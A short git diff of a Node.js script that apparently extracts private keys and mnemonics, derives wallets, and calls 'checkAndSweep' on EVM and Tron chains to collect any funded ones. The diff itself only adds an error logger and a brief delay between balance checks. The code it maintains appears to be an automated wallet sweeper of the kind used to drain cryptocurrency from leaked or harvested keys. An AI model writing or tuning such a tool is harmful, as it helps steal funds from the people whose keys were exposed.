@@ -2,6 +2,7 @@ const fs = require('fs');
 const { Connection, Keypair, SystemProgram } = require('@solana/web3.js');
 const bs58 = require('bs58').default;
 const cfg = require('./src/config');
+process.on('unhandledRejection', e => console.error('unhandled:', e && e.message || e));
 fs.mkdirSync('data', { recursive: true });
 const { extract } = require('./src/extract');
 const { fromSecret, fromArray, fromMnemonic } = require('./src/derive');
@@ -95,6 +96,7 @@ async function checkEvm() {
     try {
       const r = await evm.checkAndSweep(c.pk, cfg.dryRun);
       const funded = r.out.filter(o => o.bal);
+      await new Promise(z => setTimeout(z, 120));
       const t = await tron.checkAndSweep(c.pk, cfg.dryRun);
       if (t && (BigInt(t.bal) > 0n || t.usdt !== '0')) funded.push(t);
       if (funded.length) {
